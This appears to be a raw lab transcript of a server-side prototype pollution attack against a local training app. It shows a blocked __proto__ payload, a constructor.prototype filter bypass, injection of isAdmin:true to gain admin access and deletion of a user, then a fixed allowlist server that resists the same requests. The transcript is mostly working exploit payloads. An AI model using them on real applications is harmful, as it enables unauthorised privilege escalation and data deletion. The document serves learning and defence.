@@ -1,0 +1,87 @@
+Bypassing flawed input filters for server-side prototype pollution
+raw transcript (local lab, verified)
+
+  lab :4600 (vulnerable, server.js)   secure :4601 (fixed, secure-server.js)
+
+--- STEP 0: reset (fresh in-memory state on both servers) ---
+POST /reset -> 302 (lab) / 302 (secure)
+
+--- STEP 1: login ---
+POST /login  username=wiener&password=peter
+-> 302  Location: /my-account
+-> Set-Cookie: session=691a4fedd820a6d8046004f01be81376; Path=/; HttpOnly
+
+--- STEP 2: not admin yet ---
+GET /admin
+-> 302  Location: /
+   (user.isAdmin is read through the prototype chain: not set -> false)
+
+--- STEP 3 (chain): __proto__ attempt (blocked by the filter) ---
+POST /my-account/change-address
+Content-Type: application/json
+
+{"address_line_1":"X","__proto__":{"json spaces":10}}
+
+-> 200 (compact JSON - the blocklist stripped the "__proto__" key)
+   {"username":"wiener","firstname":"Peter","lastname":"Wiener","address_line_1":"X","address_line_2":"","city":"","postcode":"","country":"","isAdmin":false}
+
+--- STEP 4 (chain): constructor.prototype bypass - DETECTION ---
+POST /my-account/change-address
+Content-Type: application/json
+
+{"address_line_1":"X","constructor":{"prototype":{"json spaces":10}}}
+
+-> 200 INDENTED WITH 10 SPACES (Object.prototype polluted):
+   {
+             "username": "wiener",
+             "firstname": "Peter",
+             "lastname": "Wiener",
+             "address_line_1": "X",
+             "address_line_2": "",
+             "city": "",
+             "postcode": "",
+             "country": "",
+             "isAdmin": false
+   }
+   (the merge kept the existing truthy values: user['constructor']
+    -> Object, Object['prototype'] -> Object.prototype, so the
+    'json spaces' property landed on Object.prototype itself)
+
+--- STEP 5 (chain): gadget identified ---
+   the response above contains "isAdmin": false - the user object
+   has NO own isAdmin property; it is inherited through the chain
+
+--- STEP 6 (chain): privilege escalation ---
+POST /my-account/change-address
+Content-Type: application/json
+
+{"address_line_1":"X","constructor":{"prototype":{"isAdmin":true}}}
+
+-> 200 (excerpt:)
+             "isAdmin": true
+   Object.prototype['isAdmin'] = true -> user.isAdmin inherits true
+   and the admin gate now opens for every logged-in user
+
+--- STEP 7 (chain): delete carlos via the admin panel ---
+GET /admin -> 200 (admin panel; users: administrator, carlos, wiener)
+POST /admin/delete  username=carlos
+-> 302  Location: /admin
+GET /admin -> 200 (carlos gone)
+
+--- STEP 8 (chain): solved ---
+GET / -> "Solved - congratulations!"
+
+--- STEP 9 (chain): secure variant (secure-server.js, port 4601) ---
+POST /login  username=wiener&password=peter -> 302  Location: /my-account
+POST /my-account/change-address
+
+{"address_line_1":"X","constructor":{"prototype":{"json spaces":10}}}
+
+-> 200 (compact - the allowlist copies ONLY the five address
+   fields; nothing is merged, Object.prototype is never touched)
+POST /my-account/change-address
+
+{"address_line_1":"X","constructor":{"prototype":{"isAdmin":true}}}
+
+-> 200 (isAdmin stays false)
+GET /admin -> 302  Location: / (still not admin)
